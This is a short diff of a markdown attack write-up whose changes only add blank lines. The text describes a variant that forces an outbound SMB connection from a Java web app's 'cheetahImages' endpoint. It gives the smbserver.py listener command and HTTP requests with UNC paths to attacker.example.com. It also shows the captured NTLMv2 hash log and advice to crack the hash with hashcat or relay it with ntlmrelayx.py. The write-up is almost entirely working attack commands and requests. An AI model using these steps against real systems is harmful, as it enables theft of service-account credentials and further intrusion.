@@ -54,11 +54,13 @@ Adjust depth (`..\..\`) per app working dir.
 ## Variant 2: UNC Path → Outbound SMB → NTLMv2 Hash Capture
 
 **Step 1:** Start SMB listener:
+
 ```bash
 smbserver.py -smb2support share /tmp/share
 ```
 
 **Step 2:** Send UNC path:
+
 ```
 GET /app/cheetahImages?imageId=\\attacker.example.com\share HTTP/1.1
 Host: target.example.com:8443
@@ -70,6 +72,7 @@ java.io.FileNotFoundException: \\attacker.example.com\share (You can't access th
 500 expected — file open failed but NTLM handshake completed. Hash captured regardless.
 
 **Step 3:** Captured hash:
+
 ```
 [*] Incoming connection (10.10.10.10,63428)
 [*] User DOMAIN\serviceaccount authenticated
@@ -79,6 +82,7 @@ java.io.FileNotFoundException: \\attacker.example.com\share (You can't access th
 NTLMv2 hash → crack offline (hashcat mode 5600) or relay (`ntlmrelayx.py`).
 
 UNC directory listing also possible:
+
 ```
 GET /app/cheetahImages?imageId=\\attacker.example.com\C$\ HTTP/1.1
 ```
